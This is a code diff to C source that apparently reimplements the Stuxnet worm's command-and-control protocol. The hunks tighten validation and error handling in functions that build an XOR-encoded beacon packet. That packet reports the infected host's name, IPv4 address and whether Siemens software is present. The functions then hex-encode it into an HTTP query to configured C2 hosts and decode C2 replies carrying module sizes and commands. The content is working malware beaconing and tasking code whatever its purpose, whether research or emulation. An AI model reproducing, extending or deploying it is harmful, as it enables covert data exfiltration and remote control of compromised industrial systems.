@@ -32,6 +32,15 @@ const uint8_t stux_c2_response_key[31] = {
     0x0C
 };
 
+uint32_t stux_ipv4_from_octets(uint8_t first, uint8_t second,
+                               uint8_t third, uint8_t fourth)
+{
+    return (uint32_t)first |
+           ((uint32_t)second << 8) |
+           ((uint32_t)third << 16) |
+           ((uint32_t)fourth << 24);
+}
+
 static void put_le16(uint8_t *out, uint16_t value)
 {
     out[0] = (uint8_t)(value & 0xffu);
@@ -70,6 +79,23 @@ static const char *safe_string(const char *s)
     return (s != NULL) ? s : "";
 }
 
+static bool fixed_text_valid(const char *text, size_t capacity)
+{
+    return memchr(text, '\0', capacity) != NULL;
+}
+
+static bool config_strings_valid(const stux_config *cfg)
+{
+    return cfg != NULL &&
+           fixed_text_valid(cfg->good_domain_1, sizeof(cfg->good_domain_1)) &&
+           fixed_text_valid(cfg->good_domain_2, sizeof(cfg->good_domain_2)) &&
+           fixed_text_valid(cfg->c2_host_1, sizeof(cfg->c2_host_1)) &&
+           fixed_text_valid(cfg->c2_url_1, sizeof(cfg->c2_url_1)) &&
+           fixed_text_valid(cfg->c2_host_2, sizeof(cfg->c2_host_2)) &&
+           fixed_text_valid(cfg->c2_url_2, sizeof(cfg->c2_url_2)) &&
+           fixed_text_valid(cfg->s7p_path, sizeof(cfg->s7p_path));
+}
+
 size_t stux_c2_build_payload(const stux_config *cfg,
                              const stux_host_report *host,
                              uint8_t *out, size_t capacity)
@@ -84,7 +110,7 @@ size_t stux_c2_build_payload(const stux_config *cfg,
     size_t total;
     size_t p;
 
-    if (cfg == NULL || host == NULL || out == NULL) {
+    if (!config_strings_valid(cfg) || host == NULL || out == NULL) {
         return 0;
     }
 
@@ -121,7 +147,9 @@ size_t stux_c2_build_payload(const stux_config *cfg,
     put_le16(out + 0x0e, host->suite_mask);
     out[0x10] = 0u;
     out[0x11] = (uint8_t)(host->flags |
-                         (host->siemens_present ? 0x08u : 0u));
+                         (host->siemens_present
+                              ? STUX_C2_FLAG_SIEMENS_PRESENT
+                              : 0u));
 
     p = 0x12u;
     memcpy(out + p, computer, computer_len);
@@ -174,7 +202,7 @@ size_t stux_c2_build_packet(const stux_config *cfg,
     put_le32(out + 0x00, 1u);                            /* fixed value */
     /* out[0x04..0x13] = clsid (unknown; zero) */
     /* out[0x14..0x19] = six unknown bytes (zero) */
-    put_le32(out + 0x1a, host != NULL ? host->ipv4[0] : 0u);
+    put_le32(out + 0x1a, host->ipv4[0]);
     memcpy(out + STUX_C2_PACKET_HEADER_LEN, payload, payload_len);
 
     /* The payload is XOR-ed with the 31-byte key; the fixed header is not. */
@@ -228,7 +256,11 @@ size_t stux_c2_build_query(const stux_config *cfg, unsigned server_index,
     size_t pos;
     size_t hex_len;
 
-    if (cfg == NULL || host == NULL || out == NULL || capacity == 0u) {
+    if (out != NULL && capacity != 0u) {
+        out[0] = '\0';
+    }
+    if (!config_strings_valid(cfg) || host == NULL || out == NULL ||
+        capacity == 0u) {
         return 0;
     }
 
@@ -249,33 +281,36 @@ size_t stux_c2_build_query(const stux_config *cfg, unsigned server_index,
         return 0;
     }
 
-    out[0] = '\0';
     pos = append_text(out, capacity, 0u, "http://");
     if (pos == SIZE_MAX) {
-        return 0;
+        goto fail;
     }
     pos = append_text(out, capacity, pos, host_name);
     if (pos == SIZE_MAX) {
-        return 0;
+        goto fail;
     }
     pos = append_text(out, capacity, pos, slash);
     if (pos == SIZE_MAX) {
-        return 0;
+        goto fail;
     }
     pos = append_text(out, capacity, pos, url);
     if (pos == SIZE_MAX) {
-        return 0;
+        goto fail;
     }
     pos = append_text(out, capacity, pos, "?data=");
     if (pos == SIZE_MAX) {
-        return 0;
+        goto fail;
     }
 
     hex_len = stux_c2_hex_encode(packet, packet_len, out + pos, capacity - pos);
     if (hex_len == 0u) {
-        return 0;
+        goto fail;
     }
     return pos + hex_len;
+
+fail:
+    out[0] = '\0';
+    return 0;
 }
 
 bool stux_c2_decode_response(const uint8_t *encoded, size_t encoded_length,
@@ -285,19 +320,17 @@ bool stux_c2_decode_response(const uint8_t *encoded, size_t encoded_length,
     uint32_t module_size;
     uint8_t command;
 
-    if (encoded == NULL || plain == NULL || response == NULL) {
-        return false;
+    if (response != NULL) {
+        *response = (stux_c2_response){ 0 };
     }
-    if (encoded_length > plain_capacity) {
+    if (encoded == NULL || plain == NULL || response == NULL ||
+        encoded_length < 5u || encoded_length > plain_capacity) {
         return false;
     }
     memcpy(plain, encoded, encoded_length);
     stux_xor_repeating(plain, encoded_length,
                        stux_c2_response_key, sizeof(stux_c2_response_key));
 
-    if (encoded_length < 5u) {
-        return false;
-    }
     module_size = get_le32(plain);
     command = plain[4];
     if (command > 1u) {
